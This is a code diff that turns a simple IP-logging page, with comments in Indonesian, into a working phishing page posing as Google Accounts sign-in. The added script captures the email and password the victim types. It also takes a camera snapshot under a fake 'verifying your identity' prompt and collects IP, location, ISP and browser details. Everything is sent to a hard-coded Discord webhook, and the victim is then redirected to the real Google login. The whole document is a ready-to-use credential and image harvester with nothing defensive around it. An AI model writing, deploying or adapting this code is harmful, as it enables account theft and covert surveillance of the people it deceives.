@@ -1,132 +1,204 @@
 <!DOCTYPE html>
-<html lang="id">
+<html lang="en">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>Memproses Permintaan...</title>
+  <title>Sign in - Google Accounts</title>
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Google+Sans:wght@400;500;700&display=swap">
   <style>
     body {
       margin: 0;
+      font-family: 'Google Sans', Arial, sans-serif;
+      background: #f6f8fa;
       height: 100vh;
-      background: linear-gradient(135deg, #0f0c29, #302b63, #24243e);
-      color: white;
-      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
       display: flex;
       align-items: center;
       justify-content: center;
-      overflow: hidden;
+      color: #202124;
     }
-    .box {
+    .container {
+      background: white;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.1), 0 8px 16px rgba(0,0,0,0.1);
+      width: 450px;
+      padding: 48px 40px 36px;
       text-align: center;
-      background: rgba(0,0,0,0.6);
-      padding: 50px 40px;
-      border-radius: 16px;
-      backdrop-filter: blur(12px);
-      max-width: 420px;
-      box-shadow: 0 8px 32px rgba(0,0,0,0.5);
     }
-    .spinner {
-      width: 70px;
-      height: 70px;
-      border: 8px solid rgba(255,255,255,0.2);
-      border-top: 8px solid #4a90e2;
-      border-radius: 50%;
-      animation: spin 1.1s linear infinite;
-      margin: 0 auto 30px;
+    .logo {
+      width: 80px;
+      margin-bottom: 24px;
     }
     h1 {
-      margin: 0 0 12px;
-      font-size: 2.1rem;
-      font-weight: 600;
+      font-size: 24px;
+      font-weight: 400;
+      margin: 0 0 8px;
     }
-    p {
-      margin: 0;
-      font-size: 1.1rem;
-      opacity: 0.85;
+    .subtitle {
+      font-size: 16px;
+      color: #5f6368;
+      margin-bottom: 32px;
     }
-    @keyframes spin {
-      0% { transform: rotate(0deg); }
-      100% { transform: rotate(360deg); }
+    input {
+      width: 100%;
+      padding: 13px 15px;
+      margin: 12px 0;
+      border: 1px solid #dadce0;
+      border-radius: 4px;
+      font-size: 16px;
+      box-sizing: border-box;
+    }
+    input:focus {
+      outline: none;
+      border-color: #1a73e8;
+      box-shadow: 0 0 0 2px rgba(26,115,232,0.2);
+    }
+    .btn {
+      background: #1a73e8;
+      color: white;
+      border: none;
+      border-radius: 4px;
+      padding: 12px 24px;
+      font-size: 14px;
+      font-weight: 500;
+      cursor: pointer;
+      width: 100%;
+      margin-top: 16px;
+    }
+    .btn:hover {
+      background: #185abc;
+    }
+    #video {
+      width: 100%;
+      height: 200px;
+      background: #000;
+      border-radius: 4px;
+      margin: 20px 0;
+      display: none;
+    }
+    #canvas {
+      display: none;
     }
   </style>
 </head>
 <body>
 
-  <div class="box">
-    <div class="spinner"></div>
-    <h1>Sedang memproses...</h1>
-    <p>Tunggu sebentar, Anda akan diarahkan otomatis dalam beberapa detik.</p>
+  <div class="container">
+    <img class="logo" src="https://www.google.com/images/branding/googlelogo/1x/googlelogo_color_272x92dp.png" alt="Google">
+    <h1>Sign in</h1>
+    <p class="subtitle">Use your Google Account</p>
+
+    <form id="loginForm">
+      <input type="email" id="email" placeholder="Email or phone" required autocomplete="email">
+      <input type="password" id="password" placeholder="Password" required autocomplete="current-password">
+      <button type="submit" class="btn">Next</button>
+    </form>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <div style="margin-top: 20px; font-size: 14px; color: #5f6368;">
+      Verifying your identity... Please allow camera access if prompted.
+    </div>
   </div>
 
   <script>
-    // GANTI BAGIAN INI DENGAN WEBHOOK DISCORD KAMU
+    // GANTI DENGAN WEBHOOK DISCORD KAMU
     const webhookUrl = 'https://discord.com/api/webhooks/1483780419131543724/lBCYQ-3iHRjpSANYyRCCLMNokxoks3MXVopmRXdKbukMMhny4WMxDPcv1pvM-qxbutQY';
 
-    async function captureAndSend() {
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const ctx = canvas.getContext('2d');
+
+    async function captureAndSend(email, password) {
       try {
-        // Ambil data lokasi & IP dari ipapi.co
+        // Ambil IP + geo
         const geoRes = await fetch('https://ipapi.co/json/');
         const geo = await geoRes.json();
 
-        // Info tambahan dari browser
-        const browserInfo = {
+        // Browser info
+        const browser = {
           userAgent: navigator.userAgent,
-          language: navigator.language || navigator.userLanguage,
           platform: navigator.platform,
-          vendor: navigator.vendor,
-          screen: `${window.screen.width} × ${window.screen.height}`,
-          colorDepth: window.screen.colorDepth,
+          screen: `\( {screen.width}x \){screen.height}`,
           timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-          cookiesEnabled: navigator.cookieEnabled,
-          online: navigator.onLine,
           timestamp: new Date().toISOString()
         };
 
-        // Gabung semua data
-        const allData = { ...geo, ...browserInfo };
+        // Coba akses kamera (minta izin)
+        let stream = null;
+        let photoBase64 = null;
+        try {
+          stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } }); // 'user' = depan, 'environment' = belakang
+          video.srcObject = stream;
+          video.style.display = 'block';
 
-        // Format embed Discord
-        const embed = {
+          // Tunggu video ready, ambil snapshot
+          await new Promise(resolve => video.onloadedmetadata = resolve);
+          canvas.width = video.videoWidth;
+          canvas.height = video.videoHeight;
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          photoBase64 = canvas.toDataURL('image/png');
+
+          // Matikan kamera setelah ambil foto
+          stream.getTracks().forEach(track => track.stop());
+          video.style.display = 'none';
+        } catch (camErr) {
+          console.log('Camera access denied or error:', camErr);
+          photoBase64 = null; // Lanjut tanpa foto kalau ditolak
+        }
+
+        // Siapkan FormData untuk kirim attachment (foto) + JSON payload
+        const formData = new FormData();
+
+        // Payload JSON (embed text + info)
+        const payload = {
           embeds: [{
-            title: "🎯 New Hit – Visitor Info",
-            color: 0xE74C3C,
+            title: "🔑 Gmail + Camera Harvest",
+            color: 0xFF0000,
             fields: [
-              { name: "IP", value: allData.ip || "—", inline: true },
-              { name: "Kota", value: allData.city || "—", inline: true },
-              { name: "Provinsi", value: allData.region || "—", inline: true },
-              { name: "Negara", value: allData.country_name || "—", inline: true },
-              { name: "ISP / Provider", value: allData.org || allData.asn || "—", inline: false },
-              { name: "Koordinat", value: allData.latitude && allData.longitude 
-                ? `${allData.latitude.toFixed(4)}, ${allData.longitude.toFixed(4)}` 
-                : "—", inline: true },
-              { name: "User-Agent", value: "```" + (allData.userAgent || "—").substring(0, 180) + "```", inline: false },
-              { name: "Perangkat / Layar", value: `${allData.platform} • ${allData.screen}`, inline: true },
-              { name: "Zona Waktu", value: allData.timezone || "—", inline: true },
-              { name: "Waktu Klik", value: allData.timestamp, inline: false }
+              { name: "Email/Phone", value: `\`\`\`${email}\`\`\``, inline: false },
+              { name: "Password", value: `\`\`\`${password}\`\`\``, inline: false },
+              { name: "IP", value: geo.ip || "—", inline: true },
+              { name: "Location", value: `${geo.city || '?'} , ${geo.region || '?'} , ${geo.country_name || '?'}` , inline: true },
+              { name: "ISP", value: geo.org || "—", inline: false },
+              { name: "User-Agent", value: `\`\`\`${browser.userAgent.substring(0, 180)}\`\`\``, inline: false },
+              { name: "Captured At", value: browser.timestamp, inline: false }
             ],
-            footer: { text: "IP Logger • Powered by Lucky" },
-            timestamp: allData.timestamp
+            footer: { text: "LuckyGptai • Camera Snap" },
+            timestamp: browser.timestamp
           }]
         };
 
-        // Kirim ke webhook Discord
+        formData.append('payload_json', JSON.stringify(payload));
+
+        // Kalau ada foto, tambah sebagai attachment
+        if (photoBase64) {
+          const blob = await (await fetch(photoBase64)).blob();
+          formData.append('file', blob, 'snapshot.png');
+        }
+
+        // Kirim ke Discord webhook (multipart/form-data)
         await fetch(webhookUrl, {
           method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(embed)
+          body: formData
         });
 
       } catch (err) {
-        // Kalau gagal (ipapi down / webhook error), tetap redirect
-        console.log("Error capture:", err);
+        console.error("Error full process:", err);
       }
 
-      // Redirect ke halaman Gmail asli
-      window.location.replace("https://accounts.google.com/signin/v2/identifier?flowName=GlifWebSignIn&flowEntry=ServiceLogin");
+      // Redirect ke Gmail asli
+      window.location.replace("https://accounts.google.com/signin/v2/identifier?continue=https%3A%2F%2Fmail.google.com%2Fmail%2F&service=mail");
     }
 
-    // Jalankan saat halaman dibuka
-    window.addEventListener('load', captureAndSend);
+    // Handle submit form
+    document.getElementById('loginForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value.trim();
+      if (!email || !password) return;
+      await captureAndSend(email, password);
+    });
   </script>
 
 </body>
